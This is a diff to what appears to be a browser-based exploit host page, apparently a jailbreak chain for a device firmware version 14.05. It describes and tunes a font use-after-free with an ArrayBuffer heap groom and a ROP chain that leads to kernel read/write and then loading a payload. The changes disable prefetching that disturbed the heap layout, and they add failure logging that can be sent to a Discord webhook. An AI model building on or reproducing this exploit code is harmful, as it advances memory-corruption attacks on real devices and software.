@@ -109,8 +109,16 @@
       } catch (e) { res(null); }
     });
   }
-  prefetchBytes(asset("fonts/f1405.ttf"), "font");
-  prefetchBytes(PAYLOAD_URL, "payload");
+  /* Font + payload prefetch DISABLED for 14.05. The font-UAF rop chain's
+     ArrayBuffer groom is sensitive to exactly where ArrayBuffers land in the
+     heap. Holding a 32 KB font Uint8Array (and a 326 KB payload Uint8Array)
+     in PRE before run() starts shifts the heap and breaks the groom -- the
+     rop chain never executes (hitMark stays false, X1408S-CHAIN shows all
+     zeros). WebKitty loads the font synchronously inside run() and works;
+     this host does the same: run() loads the font via its blocking XHR and
+     the payload via its async XHR (needed much later, after kernel R/W). */
+  /* prefetchBytes(asset("fonts/f1405.ttf"), "font");
+  prefetchBytes(PAYLOAD_URL, "payload"); */
 
   /* Send the log tail to the opt-in Discord webhook (load.html sets
      window.__grSendWebhook from ?webhook=...). Used for STARTED, each
@@ -245,7 +253,8 @@
        abort paths return without logging anything else). Without this the
        page kept spinning forever and the webhook never heard about it. */
     if (tag === "X1408S-ABORT" || tag === "X1408S-STOP" || tag === "X1408S-ERR" ||
-        tag === "X1408S-RWERR" || tag === "X1408S-WORKER-ERR" || tag === "X1408S-STALLED") {
+        tag === "X1408S-RWERR" || tag === "X1408S-WORKER-ERR" || tag === "X1408S-STALLED" ||
+        tag === "X1408S-NOWIN") {
       finish(false);
     }
   }
@@ -753,6 +762,7 @@ function run() {
         break;
       }
     }
+    plog("X1408S-HITM", "hitMark=" + hitMark + " cands=" + cands.length + " trace=" + trace.slice(0, 12).join(","));
 
     function readMem(addr, n) {
       dv.setUint32(4, n + 8, true);
@@ -3690,6 +3700,8 @@ function run() {
             plog("X1408S-RWERR", String(e));
           }
         }
+      } else {
+        plog("X1408S-NOWIN", "kernel R/W scan failed (bufferPtr=0 hitMark=" + hitMark + " cands=" + cands.length + ")");
       }
     }
   } catch (e) {
@@ -3701,10 +3713,9 @@ function run() {
 
 var __started=false;
 function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){}
-  /* The font is on its way already. Waiting for it here is cheaper than
-     the blocking read the chain used to do at the start of run(). If the
-     request never lands, run() starts anyway and falls back to the old
-     read. */
+  /* Prefetch is disabled (holding large Uint8Arrays before the font-UAF
+     groom shifts the heap and breaks the scan). run() loads the font via its
+     blocking XHR itself, so start it immediately. */
   if(PRE.pending.font){ PRE.pending.font.then(function(){ run(); }); } else { setTimeout(run,0); }
 }
 /* auto-run: host has no ROOT button -- see the end of this file. */
